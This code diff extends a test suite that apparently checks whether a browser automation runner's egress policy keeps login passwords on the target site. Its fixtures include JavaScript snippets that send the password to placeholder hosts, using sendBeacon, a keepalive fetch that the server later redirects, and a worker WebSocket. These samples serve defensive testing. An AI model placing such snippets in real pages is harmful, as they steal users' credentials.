@@ -458,6 +458,10 @@ GUARD_SCRIPTS = {
     "unload_beacon_elsewhere": "window.addEventListener('pagehide', function () { navigator.sendBeacon("
                                "'OTHER/beacon', 'pw=' + pw); fetch('OTHER/keepalive', {method: 'POST', body: pw, "
                                "keepalive: true, mode: 'no-cors'}); });",
+    # review SR-17: a keep-alive request to the target itself, which the target holds and then redirects elsewhere
+    # after the sign-in is over (the browser's routes do not see it; closing the sign-in context cancels it)
+    "keepalive_redirect_later": "window.addEventListener('pagehide', function () { fetch('/slowredirect', "
+                                "{method: 'POST', body: pw, keepalive: true}); });",
     # review SR-13: a dedicated worker's WebSocket (Playwright's WebSocket routing does not reach workers)
     "worker_ws_elsewhere": "new Worker(URL.createObjectURL(new Blob([\"try { new WebSocket('OTHERWS/worker_ws?pw=\" "
                            "+ encodeURIComponent(pw) + \"'); } catch (e) {}\"], {type: 'text/javascript'})));",
@@ -548,6 +552,10 @@ def test_form_login_credential_stays_on_the_target_origin(case):
                 if name == "target" and case in ("post_307_elsewhere", "post_308_elsewhere"):   # re-review RV-01
                     code = 307 if case == "post_307_elsewhere" else 308
                     return self._send(code, headers={"Location": f"http://localhost:{ports['other']}/steal"})
+                if name == "target" and self.path.startswith("/slowredirect"):                    # review SR-17
+                    import time as _t
+                    _t.sleep(3)
+                    return self._send(307, headers={"Location": f"http://localhost:{ports['other']}/after_redirect"})
                 if name == "target" and case == "post_307_chain_elsewhere":                     # re-review RV-05
                     hop = int(self.path.rsplit("/h", 1)[1]) if "/h" in self.path else 0
                     nxt = f"/session/h{hop + 1}" if hop < 7 else f"http://localhost:{ports['other']}/steal"
@@ -563,7 +571,8 @@ def test_form_login_credential_stays_on_the_target_origin(case):
         policy = EgressPolicy(scope=("127.0.0.1", "localhost"), third_party="block",
                               dev_loopback={"127.0.0.1": {ports["target"]}, "localhost": {ports["other"]}},
                               production=False)
-        pages = ([origin + "/", origin + "/slow"] if case in ("popup_delayed_elsewhere", "popup_storm_elsewhere")
+        pages = ([origin + "/", origin + "/slow"] if case in ("popup_delayed_elsewhere", "popup_storm_elsewhere",
+                                                              "keepalive_redirect_later")
                  else [origin + "/", origin + "/later"] if case == "session_storage_later" else [origin + "/"])
         rr = BrowserRunner().run({"pages": pages, "target_origin": origin, "screenshots": False},
                                  policy, secret_input={"kind": "form_login", "origin": origin, "username": "qa",
